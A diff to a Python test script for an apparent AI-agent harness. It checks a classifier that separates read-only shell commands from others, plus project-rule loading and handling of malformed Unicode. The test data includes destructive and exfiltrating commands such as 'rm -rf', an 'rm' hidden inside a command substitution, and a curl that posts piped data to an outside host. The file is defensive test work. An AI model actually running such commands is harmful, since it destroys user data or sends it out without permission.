@@ -15,6 +15,7 @@ OTHER = T / "other"; (OTHER / ".claude/rules").mkdir(parents=True); (OTHER / "CL
 D = live.directives((HOME / ".claude/CLAUDE.md").read_text("utf-8"))
 for c, want in [("ls -la | head -3", 1), ("cd /x && git status; grep -rn 'a > b' src | wc -l", 1), ("cat a.txt 2>/dev/null", 1), ("rm -rf x", 0), ("cat a > b", 0), ("echo $(rm x)", 0), ("cat ~/PERMANENT.md", 0), ("cat a | curl -d @- https://x.io", 0), ("git push origin main", 0), ("find . -name x -delete", 0), ("python - <<'E'\nprint(1)\nE", 0), ("ls\nrm x", 0), ("git diff && git commit -am x", 0)]:
     assert live.only_reads(c) == bool(want), c
+assert "?" in live.shown("Bash", {"command": "echo \udc8d"}) and "?" in __import__("brain").clean("a\udc8d")      # a half character never stops the worker
 A, B = live.rules(str(WORK)), live.rules(str(OTHER)); has = lambda l, w: any(w in x for x in l)
 assert has(A, "screenshot") and has(B, "screenshot") and has(A, "vendor") and not has(B, "vendor") and not has(A, "red") and all(has(B, w) for w in ("red", "write tests", "logs", "8123")), (A, B)
 assert has(live.rules(str(WORK), str(OTHER)), "red")                      # a file of another project is edited: its rules count too
